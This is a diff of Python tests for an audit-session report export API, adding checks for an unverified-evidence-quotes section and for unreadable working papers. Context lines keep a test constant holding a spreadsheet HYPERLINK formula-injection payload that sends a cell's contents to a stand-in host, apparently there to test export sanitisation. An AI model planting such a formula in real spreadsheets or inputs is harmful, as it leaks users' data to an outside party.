@@ -38,6 +38,7 @@ from swarm.trail import append_entry, artifact_digest
 
 AUTH = {"Authorization": "Bearer test-token"}
 XLSX = "application/vnd.openxmlformats-officedocument.spreadsheetml.sheet"
+UNVERIFIED_QUOTES = "## Evidence Quotes Not Verified or Accepted by Override"
 EVIL = '=HYPERLINK("http://evil.example/?"&A1,"click")'
 
 
@@ -272,7 +273,7 @@ class TestReportExport:
         body = client.get(f"/api/sessions/{sid}/export/report.md", headers=AUTH).text
         assert "DRAFT REJECTED BY QA" in body
 
-    def test_weak_evidence_has_one_line_per_control(self, client):
+    def test_unverified_quotes_have_one_line_per_control(self, client):
         papers = make_verified_papers()
         sid = _session(
             "QA_REJECTED_PHASE_2",
@@ -284,11 +285,9 @@ class TestReportExport:
         def lines() -> list[str]:
             r = client.get(f"/api/sessions/{sid}/export/report.md", headers=AUTH)
             assert r.status_code == 200
-            if "## Findings with Weak Evidence" not in r.text:
+            if UNVERIFIED_QUOTES not in r.text:
                 return []
-            section = r.text.split("## Findings with Weak Evidence")[1].split("\n## ")[
-                0
-            ]
+            section = r.text.split(UNVERIFIED_QUOTES)[1].split("\n## ")[0]
             return [line for line in section.splitlines() if line.startswith("- ")]
 
         assert lines() == []
@@ -311,6 +310,19 @@ class TestReportExport:
         (line,) = lines()
         assert "did not verify when the fieldwork was accepted by QA override" in line
         assert "it verifies now" in line
+
+    def test_unreadable_papers_are_not_passed_over(self, client):
+        sid = _session("COMPLETED", racm=make_racm(), report=make_report(), cache=False)
+        data = session_manager.get_session(sid)
+        assert data is not None
+        snapshot = data["state_snapshot"]
+        snapshot["working_papers"] = {"findings": "not a list"}
+        session_manager.update_session(sid, state_snapshot=snapshot)
+        body = client.get(f"/api/sessions/{sid}/export/report.md", headers=AUTH).text
+        assert (
+            f"{UNVERIFIED_QUOTES}\n\nThe working papers could not be read, so no "
+            "evidence quote was checked.\n" in body
+        )
 
     def test_404_without_report(self, client):
         sid = _session("WAITING_HUMAN_GATE_2", papers=make_papers())
